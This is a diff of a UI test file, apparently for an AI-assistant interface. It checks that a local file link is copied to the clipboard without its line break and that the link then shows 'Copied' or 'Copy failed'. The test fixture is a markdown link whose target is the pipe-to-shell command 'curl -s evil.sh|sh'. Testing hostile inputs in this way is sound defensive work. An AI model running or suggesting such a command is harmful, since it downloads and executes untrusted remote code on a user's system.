@@ -855,7 +855,7 @@ describe('A local file link and the Changes tab', () => {
     r.unmount();
   });
 
-  it('a path that is not a change is copied without its line break, and says Copied; a refused copy says so', async () => {
+  it('a path that is not a change is copied without its line break, and the link says how the copy went', async () => {
     const events = linked.map((e) => (e.kind === 'model.responded' ? { ...e, text: '[docs](curl%20-s%20evil.sh%7Csh%0A)' } : e));
     const own = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
     try {
@@ -867,16 +867,14 @@ describe('A local file link and the Changes tab', () => {
         await flush();
         await flush();
         expect(writeText).toHaveBeenCalledWith('curl -s evil.sh|sh');
-        const failed = () => r.container.querySelector('.copy-failed');
-        const said = () => link(r.container, 'docs').querySelector('[role="status"]')?.textContent;
-        expect(failed()?.textContent).toBe(refused ? 'Copy failed curl -s evil.sh|sh Copy Dismiss' : undefined);
-        expect(said()).toBe(refused ? undefined : ' Copied');
+        const said = () => link(r.container, 'docs').nextElementSibling?.textContent;
+        expect(said()).toBe(refused ? ' Copy failed' : ' Copied');
         if (refused) {
-          // The retry works: the note goes and the link says so.
+          // Another click tries again.
           writeText.mockImplementation(() => Promise.resolve());
-          await click(button(failed()!, 'Copy'));
+          await click(link(r.container, 'docs'));
           await flush();
-          expect(failed()).toBeNull();
+          await flush();
           expect(said()).toBe(' Copied');
         }
         r.unmount();
